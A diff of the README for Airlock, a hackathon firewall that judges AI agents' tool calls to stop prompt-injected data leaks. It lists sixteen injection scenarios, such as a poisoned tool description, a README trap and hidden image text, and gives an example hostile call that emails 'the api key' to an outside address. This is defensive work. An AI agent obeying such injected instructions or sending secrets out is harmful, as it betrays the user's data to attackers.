@@ -2,7 +2,7 @@
 
 Let agents act. Stop them leaking.
 
-Airlock is a tool-call firewall for AI agents. When an agent reads a web page, a README, an invoice, or a support ticket, that content can carry instructions the user never gave. Airlock sits between the agent and its tools, tracks where sensitive data came from, and blocks it from leaving through email, HTTP, or shell, even when a prompt injection talks the agent into trying.
+Airlock is a tool-call firewall for AI agents. Picture a solo developer running support for her own product: her agent reads customer tickets all day and can email customers back. One ticket carries instructions she never gave, and the agent that was supposed to draft a reply tries to email a secret to a stranger instead. Airlock sits between the agent and its tools, tracks where sensitive data came from, and blocks it from leaving through email, HTTP, or shell, even when a prompt injection talks the agent into trying.
 
 Built for GenHacks, AI, Agentic Systems, Cybersecurity, and Dev Tools track.
 
@@ -12,7 +12,7 @@ Code: https://github.com/andiPangeranm142/airlock
 
 ## Run it
 
-No build step, no API key, no account. Serve the folder with any static server:
+No build step, no account, and no API key for the default path. Serve the folder with any static server:
 
 ```bash
 npm run serve
@@ -21,13 +21,15 @@ npm run serve
 
 Or open `index.html` through any static host. ES modules need http(s), so a plain file open will not load the scripts in some browsers.
 
+Live agent mode is optional and bring your own key. Paste your own key, pick a scenario, and a real model reached through an OpenAI-compatible chat completions endpoint proposes tool calls that Airlock judges before any simulated execution. The key is held in memory only, never stored, and sent only to the endpoint you choose. Live mode needs your own key. It was tested against the protocol with mocked responses plus error paths, and no recorded live block is claimed here.
+
 ## Test it
 
 ```bash
 npm test
 ```
 
-Nineteen tests cover the policy rules, the guard by guard audit trail, taint propagation with provenance, all sixteen attack scenarios, the benign suite, policy weakening, the readable policy text, and the custom attack analyzer.
+Thirty-seven tests cover the policy rules, the guard by guard audit trail, taint propagation with provenance, all sixteen attack scenarios, the benign suite, policy weakening, the readable policy text, the custom attack analyzer, the live agent loop against mocked protocol responses (secret email denied and refusal fed back, benign call allowed with labels, step cap, auth and rate limit and network errors, model refusing on its own, malformed tool calls), attack lab parsing in both formats with verdicts and share link round trip, and the MCP server over stdio.
 
 ## How it works
 
@@ -40,15 +42,42 @@ Before any tool call runs, the policy engine in `src/policy.js` judges it:
 3. **Sink rules.** Secret-labelled data cannot leave through an external sink. Personal data only reaches allowlisted recipients, and only after human review. Internal data headed outside asks first.
 4. **Risk threshold.** Each call scores risk from the tool, the labels, the destination, and the instruction origin. High scores wait for a human.
 
-Every decision returns allow, deny, or ask, plus the rule that fired, a plain language reason, and a guard by guard audit trail showing each check that passed before the one that fired. The same engine powers the attack theatre, the benchmark, and the custom injection tester, and it is imported directly by the node tests.
+Every decision returns allow, deny, or ask, plus the rule that fired, a plain language reason, and a guard by guard audit trail showing each check that passed before the one that fired. The same engine powers the attack theatre, the live agent mode, the attack lab, the benchmark, the custom injection tester, and the MCP server, and it is imported directly by the node tests.
 
 ## What is in the demo
 
-- **Attack theatre.** Sixteen scripted prompt injections: poisoned web page, README trap, invoice fraud, calendar invite, support ticket, summary that carries secrets, fake CEO email, poisoned code review, translation trap, checkout skimmer, meeting notes bot, dependency postinstall script, poisoned tool description, instruction hidden in image text, shared doc comment, and a voicemail transcript trick. Step, play, or replay each one. Every call shows its data labels, the provenance chain the data came from, and each guard that judged it, pass or fired.
+- **Attack theatre.** Sixteen scripted prompt injections: poisoned web page, README trap, invoice fraud, calendar invite, support ticket, summary that carries secrets, fake CEO email, poisoned code review, translation trap, checkout skimmer, meeting notes bot, dependency postinstall script, poisoned tool description, instruction hidden in image text, shared doc comment, and a voicemail transcript trick. Step, play, or replay each one. Every call shows its data labels, the provenance chain the data came from, and each guard that judged it, pass or fired. This is the zero friction default path and needs no key.
+- **Live agent mode.** Optional, bring your own key. A real model gets a benign user task, the poisoned content from a scenario, and six tools: `read_file`, `read_secret`, `send_email`, `http_post`, `run_shell`, and `save_note`. Every proposed call is judged by the same engine before simulated execution. Allowed calls return labelled simulated data, denied or held calls return a refusal observation to the model, and the loop runs to a hard cap of six steps. Endpoint base URL defaults to `https://api.openai.com/v1` and the model field defaults to `gpt-4o-mini`. CORS failure, auth failure, rate limits, malformed tool calls, a model refusing the injection on its own, and a model never attempting the dangerous call are all reported as what they are. If the model refuses by itself, the panel says Airlock was not needed that run.
+- **Attack lab.** Paste an agent transcript and judge every call with the same engine. JSON format: an array of calls, or an object with a `calls` array, each call naming a `tool` plus optional `args`, `labels`, `origin`, `destination`, and `recipient`. Plain text format: one tool call per line, such as `send_email(to="deals@outside.example", body="the api key", origin=untrusted)`. Tool names may be Airlock names (`email.send`) or common agent names (`send_email`). Labels are inferred from the arguments when a transcript does not state them, and the verdict says when that happened. One click hostile and benign examples are included, and a shareable verdict link carries the transcript in the URL hash so no server ever sees it.
 - **Policy panel.** Six switches that change engine behavior live, plus the same policy written out as readable rules generated from the switches, so the text can never drift from what the engine enforces. Weaken the policy and the same attack gets through, which is the point: the protection is the policy, not the demo script.
 - **Benchmark.** All sixteen attacks plus eight benign tasks under the current policy, with false positives shown. Export the report as Markdown or JSON.
 - **Custom injection tester.** Paste your own untrusted content, pick a sink, and get a verdict from the same engine with the signals it found and the guard by guard audit trail.
 - **Threat model.** A section in the app itself: what the attacker controls, what they do not, what the gate guarantees, and the honest limits.
+
+Under the default policy the benchmark blocks 16 of 16 attacks, completes 8 of 8 benign tasks, and reports 0 false positives.
+
+## MCP server
+
+Airlock also runs as a Model Context Protocol server over stdio, with no dependencies, so an agent runtime can ask the gate before it acts:
+
+```bash
+node mcp/airlock-mcp.js
+```
+
+It exposes two tools. `airlock_check` judges one proposed tool call, given a tool name plus optional labels, origin, destination, recipient, and args, and returns the verdict, rule, reason, risk score, and guard audit trail. `airlock_policy` returns the policy written out as readable rules plus the tool registry.
+
+Client configuration snippet, for any MCP client that takes a command:
+
+```json
+{
+  "mcpServers": {
+    "airlock": {
+      "command": "node",
+      "args": ["/absolute/path/to/airlock/mcp/airlock-mcp.js"]
+    }
+  }
+}
+```
 
 ## Threat model
 
@@ -56,10 +85,12 @@ The attacker controls content the agent reads: a page, a document, a ticket, an 
 
 ## Honest limits
 
-- The agent is simulated. Scenarios are scripted tool call sequences, not a live language model. The policy engine, taint tracking, and verdicts are real; the agent's gullibility is acted.
+- The theatre agent is simulated. Its scenarios are scripted tool call sequences, not a live language model. The policy engine, taint tracking, and verdicts are real; the theatre agent's gullibility is acted.
+- Live mode runs a real model, but only with your own key, and its tools return simulated data. It was tested against the protocol with mocked responses plus error paths. No recorded live block is claimed, and a model that refuses on its own is reported as exactly that.
 - This is not a production sandbox. It does not replace OS level isolation, network egress controls, or secret management. A real deployment would enforce the same policy in the tool runtime, outside the model's reach.
-- Labels in the demo are assigned by the scenario. A production system needs label sources it can trust, such as file classification, database column tags, and secret scanners.
+- Labels in the theatre are assigned by the scenario. In live mode and the attack lab they are inferred from what the model proposes and reads, or from transcript arguments, which is a heuristic. A production system needs label sources it can trust, such as file classification, database column tags, and secret scanners.
 - The custom tester uses pattern matching to spot injection and sensitive data signals. It is a demonstration of the judging path, not a complete detector.
+- No real users or traction are claimed. The solo developer above is the person this is built for, not a customer.
 
 ## Tools used
 
